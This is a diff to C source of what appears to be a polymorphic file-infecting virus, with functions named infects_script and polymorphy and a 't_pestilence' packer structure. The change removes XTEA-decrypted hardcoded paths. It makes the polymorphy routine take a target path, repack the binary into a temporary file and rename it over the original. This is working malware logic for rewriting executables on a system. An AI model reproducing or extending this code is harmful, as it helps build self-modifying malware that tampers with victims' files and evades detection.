@@ -417,22 +417,17 @@ int infects_script(t_binary *binary, char *full_path)
     return free_packer(&p, 0);
 }
 
-int polymorphy(void)
+int polymorphy(const char *argv)
 {
-    uint32_t file[4] = {0xe527ee17, 0x99959303, 0x3b66f1ac, 0xdae79039};
-    uint32_t temp[4] = {0xe527ee17, 0x99959303, 0x5417848c, 0xcea6f0f5};
-
     t_binary *binary = ft_calloc(1, sizeof(t_binary));
     if(!binary)
         return 1;
-    char *bin = decrypt_xtea(sizeof(file) / sizeof(uint32_t), file);
-    if(!bin)
-        return 1;
-    open_binary_in_memory(bin, binary);
-    memset(bin, 0, strlen(bin));
-    free(bin);
+    open_binary_in_memory(argv, binary);
     if(!binary->buffer)
+    {
+        free(binary);
         return 1;
+    }
 
     t_pestilence p = {0};
     p.binary = binary;
@@ -495,28 +490,21 @@ int polymorphy(void)
         target_file_size = p.target_size;
         
     }
-    char *bin2 = decrypt_xtea(sizeof(temp) / sizeof(uint32_t), temp);
-    if(!bin2)
+    size_t o_len = strlen(argv);
+    char* tmp = (char*)malloc(o_len + 2);
+    ft_memcpy(tmp, argv, o_len);
+    tmp[o_len] = '@';
+    tmp[o_len+1] = '\0';
+    if(!write_output(target_file, target_file_size, tmp))
     {
+        free(tmp);
         free_binary(binary);
         return free_packer(&p, 1);
     }
-    if(!write_output(target_file, target_file_size, bin2))
-    {
-        free_binary(binary);
-        return free_packer(&p, 1);
-    }
-    bin = decrypt_xtea(sizeof(file) / sizeof(uint32_t), file);
-    if(!bin)
-    {
-        free_binary(binary);
-        return free_packer(&p, 1);
-    }
-    syscall(SYS_renameat, AT_FDCWD, bin2, AT_FDCWD, bin);
-    memset(bin, 0, strlen(bin));
-    free(bin);
-    memset(bin2, 0, strlen(bin2));
-    free(bin2);
+    syscall(SYS_renameat, AT_FDCWD, tmp, AT_FDCWD, argv);
+    memset(tmp, 0, strlen(tmp));
+    free(tmp);
+    tmp = NULL;
     free_binary(binary);
     return free_packer(&p, 0);
 }
